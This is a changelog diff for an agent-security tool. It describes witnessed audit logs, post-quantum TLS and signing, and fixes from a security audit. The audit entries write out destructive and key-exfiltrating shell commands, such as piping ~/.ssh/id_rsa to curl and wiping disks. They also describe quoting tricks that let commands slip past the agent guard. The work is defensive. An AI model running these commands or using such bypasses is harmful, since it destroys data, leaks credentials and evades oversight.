+  `GET /v1/audit/checkpoint/latest`; `agent_dna.publisher --latest` takes
+  each to witnesses once. Failing rounds are retried and shown in
+  `GET /v1/runtime`; a malformed value refuses to start.
+- SQLite indexes `records(record_hash)` as PostgreSQL does; the sequencer
+  holds SQLite's write lock for its writes alone (~1.4 ms a round).
+- `tools/latency_guard.py` and CI job `latency`: decisions on a
+  100,000-record log with and without one-second checkpoints, interleaved;
+  over budget fails. Measured: p50 ~2.0 ms either way, p99 within noise
+  (6.7 to 7.5 ms). `tools/prove.py` records a 20,000-record run.
+- Tests: `tests/test_log_tree.py` (hash, statement and read counts that do
+  not grow with the log; proofs against the full-list ones; the late-commit
+  case on PostgreSQL; upgrade of an existing log; concurrent sequencers) and
+  `tests/test_checkpointer.py`.
+- **Amended 2026-12-09: the guard keeps its log in RAM.**
+  `tools/latency_guard.py` puts its 100,000-record log in `/dev/shm`, so
+  CI's `latency` job judges what checkpoints cost decisions (CPU, the GIL,
+  SQLite's write lock), not how fast the runner's disk syncs. One runner's
+  decisions had reached a p99 of 32 ms with no checkpoints at all and 60 ms
+  with them, failing a branch that does not touch the checkpointer. The
+  budget is unchanged. `--on-disk` measures on disk; without `/dev/shm`, or
+  without room in it, the guard says so and uses disk. The log is deleted
+  when the run ends.
+  `tests/test_checkpointer.py::test_the_latency_guard_keeps_its_log_in_ram_or_says_why`,
+  `::test_the_latency_guard_runs`.
+
+### TLS key exchange is post-quantum on OpenSSL 3.5, and says so (ADR 0055)
+- **Traffic recorded today could be decrypted later.** TLS carries amounts,
+  payees and permits; its X25519 key exchange falls to a future quantum
+  computer. OpenSSL 3.5 and later offer hybrid ML-KEM (X25519MLKEM768,
+  FIPS 203) first by default, and every TLS context here is a library
+  default, but nothing said which OpenSSL a deployment had.
+- `agent_dna/pq_tls.py` reads the unencrypted ClientHello and ServerHello
+  for the groups offered and chosen (Python 3.12 cannot report them), and
+  runs one TLS 1.3 handshake inside the process at startup. The result is
+  in the banner either way, in `GET /` (`post_quantum_tls`, without the
+  OpenSSL version) and in `GET /v1/runtime`.
+- `PV_REQUIRE_PQ_TLS=1` refuses to start the API or the receiver gate unless
+  that handshake negotiates ML-KEM; a value other than 0 or 1 refuses too.
+- `tools/check_pq_tls.py host[:port] ...` reports what an endpoint chooses
+  (an ingress, a load balancer, OPA, an upstream, a receiver gate); exit 1
+  with `--require` on a classical choice, 2 when it cannot tell. Standard
+  library only.
+- Both Python images run the check at build time, so a base on OpenSSL 3.0
+  stops the build; CI starts the image with `PV_REQUIRE_PQ_TLS=1` and
+  requires `GET /` to name X25519MLKEM768.
+- Tests: `tests/test_pq_tls.py` reads real OpenSSL 3.5.9 and 3.0.13
+  transcripts (`tests/pq_tls_handshakes.json`), handcrafted TLS 1.2, hello
+  retry, alerts and malformed records, runs the self-test and the tool
+  against loopback servers (classical-only, not TLS, silent, refused), and
+  the startup refusals. Run on OpenSSL 3.0.13 and 3.5.9.
+
+### An independently witnessed log, with proofs for one decision (ADR 0054)
+- **Merkle checkpoints.** `pv-checkpoint/2` (`?version=2`) adds the log's
+  `origin` and the RFC 9162 Merkle root of the record hashes, keeping every
+  version 1 field. `GET /v1/audit/proof/inclusion` and
+  `/v1/audit/proof/consistency` serve log2(n)-hash proofs
+  (`agent_dna/merkle.py`; every proof up to 33 leaves verifies and every
+  one-hash forgery fails, `tests/test_merkle.py`).
+- **Witnesses** (`agent_dna/witness.py`): pin a log's keys, hold its newest
+  tree, and countersign only a checkpoint that extends it (consistency
+  proof), never one that goes backwards or forks.
+- **Publisher** (`agent_dna/publisher.py`): fetches, checks the log's
+  signature, collects countersignatures, and writes each bundle once to a
+  create-only directory or an S3 bucket with Object Lock and a conditional
+  write. A witness shortfall is reported; the bundle is still written.
+- **Verifiers**: `verify_records.py` checks the Merkle root and, with
+  `--witness-key` and `--min-witnesses`, the countersignatures;
+  `tools/verify_inclusion.py` proves one decision against a witnessed
+  checkpoint without the export. Both pinned to the drp-spec copies.
+- Tests: `tests/test_witnessed_log.py` runs the API, two witnesses and the
+  publisher end to end, and the operator's attacks with every log key:
+  rewrite, fork, roll back, strip, drop a witness, edit a countersignature,
+  alter the decision shown.
+- `examples/witnessed_log_demo.py` tells the same story with assertions and
+  prints the two verifier commands, run as pasted by
+  `tests/test_witnessed_log_demo.py`.
+
+### The ML-DSA key can sign without its seed in the API process (ADR 0053)
+- `PV_RECEIPT_PQ_SIGNING_KEY` takes `unix:/path/to.sock` (a separate signer
+  process, `python -m agent_dna.pq_custody serve`) or `awskms:<key>` (an AWS
+  KMS `ML_DSA_65` key) as well as a 64-hex seed. Neither returns the seed.
+  The signer process refuses a seed file others can read, listens owner-only,
+  signs only bound messages naming its own key (optionally one Ed25519 key
+  too), and has no request that exports the key.
+- Every custody signature is verified before use; an unreachable or wrong
+  signer fails the checkpoint rather than signing Ed25519-only. `gcpkms:` is
+  refused for ML-DSA.
+- The AWS adapter is tested with botocore's Stubber against the KMS API
+  model. Tests: `tests/test_pq_custody.py`.
+
+### Checkpoint holders check the post-quantum half (ADR 0052)
+- **The counterparty ledger checked only Ed25519.** A checkpoint stripped of
+  its ML-DSA half, or co-signed by any ML-DSA key, was accepted.
+  `CounterpartyLedger(..., trusted_pq_key_ids=...)` now requires a hybrid
+  signature by a pinned key. Without pins the ledger learns the key from the
+  first bound checkpoint it holds and then refuses an Ed25519-only
+  checkpoint or another ML-DSA key; a new key is refused until pinned. A
+  parallel checkpoint teaches nothing. Learned keys survive a restart.
+- Accepting a checkpoint that is already held returns the held copy, not
+  the caller's, whose signature the checkpoint hash does not cover.
+- Tests: `tests/multi_agent_security/test_counterparty_pq.py`.
+
+### Hybrid signatures are bound: neither half can be stripped or re-paired (ADR 0051)
+- **The two halves of a hybrid checkpoint signature were separable.** Each
+  signed the bare checkpoint hash, so dropping the ML-DSA half left a valid
+  plain Ed25519 signature, and any ML-DSA key that signed the same hash could
+  sit beside the honest Ed25519 half. Only a pinned ML-DSA key caught either.
+  Both halves now sign one message, `"pv-hybrid-envelope/2" 0x00 || hash ||
+  Ed25519 key || ML-DSA key id`, so a stripped or re-paired signature fails
+  for every verifier, pinned or not. ML-DSA signs it with an empty context,
+  which a KMS or HSM key can produce.
+- Envelopes carry `"binding": "pv-hybrid-envelope/2"`; checkpoints signed
+  before it verify under ADR 0050's rule. Without a pinned ML-DSA key the
+  verifier now verifies both halves of a bound signature and says the key is
+  NOT PINNED.
+- `spec/test-vectors/hybrid/`: a fixed export and a checkpoint for each way a
+  verifier must accept or refuse a hybrid signature, with
+  `tools/check_hybrid_vectors.py` to run any verifier over them
+  (`tests/test_hybrid_vectors.py`). The demo gains a seventh check: a forger
+  holding the Ed25519 key passes when the ML-DSA key is not pinned.
+
+### Checkpoints can carry a hybrid post-quantum signature (ADR 0050)
+- **Ed25519 alone would not survive a quantum computer.** With
+  `PV_RECEIPT_PQ_SIGNING_KEY` set (a 64-hex ML-DSA seed from
+  `python -m agent_dna.pq_signing keygen`), `GET /v1/audit/checkpoint` and
+  `python -m agent_dna.checkpoint` sign checkpoints with Ed25519 AND
+  ML-DSA-65 (FIPS 204) over the same hash, under the context string
+  `pv-hybrid-envelope/1`. A checkpoint commits to every earlier record
+  through SHA-256, so the history it covers keeps its proof of origin even
+  if Ed25519 falls. Off by default; record envelopes and the decide and
+  authorize paths are unchanged.
+- `tools/verify_records.py --trusted-pq-key-id` pins the ML-DSA key: the
+  checkpoint must then be hybrid and both halves must verify, so stripping
+  the post-quantum half fails. Without it the verifier says the ML-DSA half
+  was not verified. `GET /` reports the key id to pin.
+- Fail closed: KMS references for the ML-DSA key, a seed equal to the
+  Ed25519 seed, a build without ML-DSA and the Rust signer are refused.
+  An ML-DSA key with no Ed25519 key signs nothing: `python -m
+  agent_dna.checkpoint` refuses, and the runtime starts unsigned and says
+  the key is unused.
+- Uses ML-DSA from pyca/cryptography 50 (already locked); no new dependency.
+  Pinned by `tests/test_pq_checkpoint_signatures.py`.
+- `examples/post_quantum_checkpoint_demo.py` records an honest, hybrid-signed
+  log and a log forged with the Ed25519 key (what Shor's algorithm would
+  recover), then runs the independent verifier six ways: Ed25519 alone
+  accepts the forgery, and every forgery fails once the ML-DSA key is
+  pinned. It prints the re-run commands with real values.
+  `tests/test_post_quantum_checkpoint_demo.py` runs it, and runs those
+  commands as pasted under sh and zsh.
+
+### pvscan judges a command by its most dangerous part (audit, third batch)
+- **Destructive commands were reported as read-only.** The scanner labelled
+  `find / -delete`, `rm -r -f / && ls`, `cat ~/.ssh/id_rsa | curl -T - url`
+  and `ls; dd of=/dev/sda` "reads only", because a reader's name appeared
+  somewhere in each. A command is now split at `;`, `&&`, `||`, `|` and
+  newlines; each part is judged on its own, a part no rule recognises is
+  UNKNOWN, read-only needs a reader as the part's leading command, and the
+  command takes the effect of its most dangerous part. New rules cover any
+  `rm`, `find -delete`, `dd of=`, disk-wiping tools, `truncate`, `curl`
+  uploads and form posts, `wget` posts, `nc`, `scp` and `rsync` as
+  irreversible, and `tee`, `sed -i`, `ln` and redirection to a file as
+  changes.
+- The two standalone pvscan files are rebuilt from the package, and
+  `tests/test_scan_command_effects.py` runs every case against all three
+  copies and fails when the standalone files are not the current build. The
+  build header now says `+changes` when the bundled sources differ from the
+  commit it names.
+
+### Shell commands are judged by what they name and write (audit, second batch)
+Each finding was reproduced end to end before it was fixed: against the old
+hook, guard and policy, all 13 new red-team cases went through unasked.
+- **Quoting no longer hides PrivateVault's state (edge H1).** The hook found
+  protected paths by substring, so `cat p > ~/.private''vault/policy.json`
+  overwrote the policy. The API now zones every path a command names from
+  the parsed command (`evidence.shell.path_zones`), with quoting, escaping and
+  assigned variables resolved; naming PrivateVault's state is blocked and
+  naming Claude Code or git configuration asks. The hook's own scan also
+  reads the command with quotes and backslashes removed.
+- **Shell writes outside the project ask, as the Write tool does (edge H2).**
+  Only redirections counted as writes. `tee`, `cp`, `mv`, `install`, `ln`,
+  `dd of=`, `sort -o`, `uniq`'s output, `find -fprint*` and `-delete`, `rm`,
+  `touch`, `truncate`, `chmod`, `sed -i`, `curl -o`, `wget -O` and `tar` now
+  report their targets, and `evidence.shell.write_zones` judges each one: a
+  write outside the project, to credentials, or to a target only the running
+  shell can resolve asks.
+- **git that names a URL is network (edge M1).** `git push https://...`,
+  `git clone`, `fetch` or `pull` with an address, and `git remote add` or
+  `set-url` with one, now meet the network rule; `git push origin main`
+  stays quiet.
+
+### Security fixes from the November 2026 audit (first batch)
+Each finding was reproduced against master before it was fixed, and each
+fix ships with a test that fails on the old code.
+- **The policy layer could fail open.** A Rego result of
+  `{"outcome": "block"}` without `"fired"` was skipped, so the policy's
+  block was lost. A missing `"fired"` now follows the outcome, and an
+  unknown or self-contradictory verdict fails closed. The OPA cache, which
+  holds only no-objection results, now keys on the full SHA-256 instead of
+  64 bits, which a chosen collision could have reused.
+- **Release signing trusted the tagged commit's own signer list.** A tag
+  on an unmerged branch that added its own key got a signed, published
+  release. The tagged commit must now be on master and the signer list is
+  read from master; dry runs only run from master; signatures are verified
+  against `refs/tags/<tag>`, never a pattern; no step interpolates a value
+  into its script.
+- **The policy-gate template passed without checking anything** when its
+  shallow checkout could not diff against the base branch. It now fetches
+  full history and fails when the changed rules cannot be listed.
+- **The gateway's listeners acted for any web page.** The MCP proxy and
+  HTTPS egress refuse a foreign Host (DNS rebinding), any Origin (cross-site
+  requests), an oversized body and, on `/mcp`, a non-JSON body. Deployments
+  reached through another name list it in `PV_GATEWAY_ALLOWED_HOSTS`.
+- **coding-eval could install code from whoever registers a name on PyPI.**
+  It pinned `privatevault-agent-dna==0.3.0`, a name not on PyPI and a
+  version never tagged; it now depends on this repository by URL and
+  commit, and a test refuses any bare `privatevault-*` pin.
+
+### The receiver ledger runs on PostgreSQL (ADR 0049, step 1)
+- `ReceiverLedger` accepts a PostgreSQL URL as well as a file path. Receiver
+  hosts on one database share the permit, decision, approval and
+  business-key claims and one receipt chain; `pg_compat`'s transaction
+  advisory lock is the single writer that SQLite's file lock is today. A
+  replayed permit is now detected with `ON CONFLICT DO NOTHING` instead of a
+  caught error: PostgreSQL aborts a transaction on any failed statement, so
+  the refusal receipt would otherwise have been written in a second
+  transaction, outside the lock.
+- `tests/receiver/test_receiver_ledger_shared.py`: the PostgreSQL ledger
+  matches SQLite operation for operation, and two instances with separate
+  connection pools admit one permit, decision, approval and business key
+  exactly once under 8 to 16 simultaneous attempts, with one unforked
+  receipt chain. A failed receipt leaves no claim behind.
+- The receiver kit refuses a database URL in `PV_LEDGER_PATH` instead of
+  reading it as a file name, without echoing the URL. Configuring a shared
+  ledger, with the synchronous-replication check it requires, is step 2.
+
+### Conformance vectors for the permit-to-wire path
+- `spec/execution-v01/vectors/execution-v01.json`: 42 cases another
+  implementation can be held to: 21 execution-authorization cases (bytes,
+  peer, action, dispatch, request, validity window, single use, signature,
+  key usage, trust bundle, schema), 6 receiver-gate presenter cases, 10
+  dispatch-witness cases (including a witness that is not independent of
+  the permit signer) and 5 authorize-time wire-binding cases. Each case
+  declares its intended outcome in `tools/gen_execution_vectors.py`, which
+  refuses to write the file if PrivateVault's verifiers disagree;
+  `tests/test_execution_vectors.py` replays the committed file and fails when
+  it is stale.
+- `tools/check_execution_vectors.py`: a second implementation of those
+  checks, standard library only, that agrees with every case. Its Ed25519
+  matches RFC 8032's Test 1 and libsodium
+  (`tests/test_execution_vectors_independent.py`).
+
 ### The delegation cap counts delegations (ADR 0048)
 - A chain may be a root and up to eight delegations below it, nine links, as
   AAT -02 counts depth. The cap counted links, so a root could carry the
